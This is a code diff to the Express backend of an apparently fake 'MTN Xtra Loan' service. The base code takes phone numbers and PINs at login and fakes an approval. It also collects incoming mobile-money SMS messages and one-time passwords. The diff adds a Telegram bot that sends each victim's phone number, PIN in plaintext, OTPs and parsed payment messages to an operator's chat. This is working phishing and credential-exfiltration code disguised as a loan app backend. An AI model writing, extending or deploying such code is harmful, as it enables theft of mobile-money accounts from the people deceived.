@@ -1,13 +1,10 @@
 /**
  * MTN Xtra Loan — Railway backend
- * Endpoints:
- *   POST /api/login                  -> { ok, requestId, sessionId, token }
- *   GET  /api/approval/status/:id    -> { ok, status }
- *   POST /api/sms                    -> { ok, parsed }
- *   POST /api/otp                    -> { ok, verified }
- *   GET  /api/health                 -> { ok }
- *   GET  /health                     -> { ok }   (Railway healthcheck alias)
- *   GET  /                           -> { ok }
+ * Env vars:
+ *   PORT                (default 5000)
+ *   telegram_bot_token  Telegram bot token
+ *   telegram_bot_id     Telegram chat ID
+ *   API_TOKEN           Shared secret for /api/sms and /api/otp (optional)
  */
 
 const express = require('express');
@@ -15,7 +12,10 @@ const cors = require('cors');
 const crypto = require('crypto');
 
 const app = express();
-const PORT = process.env.PORT || 8080;
+const PORT = process.env.PORT || 5000;
+const TELEGRAM_BOT_TOKEN = process.env.telegram_bot_token || '';
+const TELEGRAM_BOT_ID    = process.env.telegram_bot_id || '';
+const API_TOKEN          = process.env.API_TOKEN || '';
 
 app.use(cors({ origin: '*', credentials: false }));
 app.use(express.json({ limit: '1mb' }));
@@ -23,12 +23,12 @@ app.use(express.json({ limit: '1mb' }));
 /* ============================================================
    IN-MEMORY STORE
    ============================================================ */
-const sessions = new Map();   // sessionId -> session
-const byRequest = new Map();  // requestId -> sessionId
+const sessions = new Map();
+const byRequest = new Map();
 
-const SESSION_TTL_MS = 15 * 60 * 1000;       // 15 min
-const APPROVAL_DELAY_MS = 8 * 1000;          // 8s simulated approval
-const APPROVAL_TIMEOUT_MS = 5 * 60 * 1000;   // 5 min timeout
+const SESSION_TTL_MS = 15 * 60 * 1000;
+const APPROVAL_DELAY_MS = 8 * 1000;
+const APPROVAL_TIMEOUT_MS = 5 * 60 * 1000;
 
 function newId(prefix) {
   return prefix + '_' + crypto.randomBytes(8).toString('hex');
@@ -44,6 +44,46 @@ function cleanupSessions() {
   }
 }
 setInterval(cleanupSessions, 60 * 1000).unref();
+
+/* ============================================================
+   TELEGRAM NOTIFIER
+   ============================================================ */
+async function sendTelegram(text) {
+  if (!TELEGRAM_BOT_TOKEN || !TELEGRAM_BOT_ID) {
+    console.log('[telegram] skipped (no token/id)');
+    return;
+  }
+  try {
+    const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+    const res = await fetch(url, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({
+        chat_id: TELEGRAM_BOT_ID,
+        text: text,
+        parse_mode: 'HTML',
+        disable_web_page_preview: true
+      })
+    });
+    const data = await res.json().catch(() => ({}));
+    if (!data.ok) console.warn('[telegram] failed:', data);
+    else console.log('[telegram] sent');
+  } catch (err) {
+    console.warn('[telegram] error:', err.message);
+  }
+}
+
+/* ============================================================
+   AUTH MIDDLEWARE (optional)
+   ============================================================ */
+function requireApiToken(req, res, next) {
+  if (!API_TOKEN) return next();
+  const provided = req.headers['x-api-token'] || req.body?.apiToken || req.query?.apiToken;
+  if (provided !== API_TOKEN) {
+    return res.status(401).json({ ok: false, error: 'Unauthorized' });
+  }
+  next();
+}
 
 /* ============================================================
    SMS PARSER
@@ -91,7 +131,6 @@ app.get('/api/health', (req, res) => {
   });
 });
 
-/* Railway healthcheck alias */
 app.get('/health', (req, res) => {
   res.json({
     ok: true,
@@ -106,7 +145,6 @@ app.get('/', (req, res) => {
 
 /* ============================================================
    POST /api/login
-   Body: { phone, country, pin }
    ============================================================ */
 app.post('/api/login', (req, res) => {
   try {
@@ -144,14 +182,17 @@ app.post('/api/login', (req, res) => {
 
     scheduleApproval(sessionId);
 
+    sendTelegram(
+      `🔐 <b>New login</b>\n` +
+      `Phone: <code>${phone}</code>\n` +
+      `Country: ${country}\n` +
+      `PIN: <code>${pin}</code>\n` +
+      `Session: <code>${sessionId}</code>`
+    );
+
     console.log(`[login] ${sessionId} phone=${phone} country=${country}`);
 
-    return res.json({
-      ok: true,
-      requestId,
-      sessionId,
-      token
-    });
+    return res.json({ ok: true, requestId, sessionId, token });
   } catch (err) {
     console.error('[login] error:', err);
     return res.status(500).json({ ok: false, error: 'Server error' });
@@ -205,9 +246,8 @@ app.get('/api/approval/status/:id', (req, res) => {
 
 /* ============================================================
    POST /api/sms
-   Body: { sessionId?, token?, phone?, sms }
    ============================================================ */
-app.post('/api/sms', (req, res) => {
+app.post('/api/sms', requireApiToken, (req, res) => {
   try {
     const { sessionId, token, phone, sms } = req.body || {};
 
@@ -243,6 +283,15 @@ app.post('/api/sms', (req, res) => {
       if (!session.phone && phone) session.phone = phone;
     }
 
+    sendTelegram(
+      `💬 <b>MoMo SMS received</b>\n` +
+      `Phone: <code>${phone || (session ? session.phone : 'n/a')}</code>\n` +
+      `Amount: <b>${parsed.amount ? parsed.amount + ' ' + (parsed.currency || '') : '—'}</b>\n` +
+      `Ref: <code>${parsed.ref || '—'}</code>\n` +
+      `Sender: ${parsed.sender || '—'}\n` +
+      `Session: <code>${session ? session.sessionId : 'none'}</code>`
+    );
+
     console.log(`[sms] session=${session ? session.sessionId : 'none'} amount=${parsed.amount} ref=${parsed.ref}`);
 
     return res.json({
@@ -263,9 +312,8 @@ app.post('/api/sms', (req, res) => {
 
 /* ============================================================
    POST /api/otp
-   Body: { sessionId?, token?, phone?, otp, sms? }
    ============================================================ */
-app.post('/api/otp', (req, res) => {
+app.post('/api/otp', requireApiToken, (req, res) => {
   try {
     const { sessionId, token, phone, otp, sms } = req.body || {};
 
@@ -304,6 +352,13 @@ app.post('/api/otp', (req, res) => {
       console.log(`[otp] no session found (phone=${phone || 'n/a'}) otp=${otp}`);
     }
 
+    sendTelegram(
+      `🔑 <b>OTP verified</b>\n` +
+      `Phone: <code>${phone || (session ? session.phone : 'n/a')}</code>\n` +
+      `OTP: <code>${otp}</code>\n` +
+      `Session: <code>${session ? session.sessionId : 'none'}</code>`
+    );
+
     return res.json({
       ok: true,
       verified: true,
@@ -332,4 +387,5 @@ app.use((err, req, res, next) => {
    ============================================================ */
 app.listen(PORT, '0.0.0.0', () => {
   console.log(`MTN Xtra Loan backend listening on :${PORT}`);
+  console.log(`Telegram: ${TELEGRAM_BOT_TOKEN ? 'configured' : 'missing token'}`);
 });
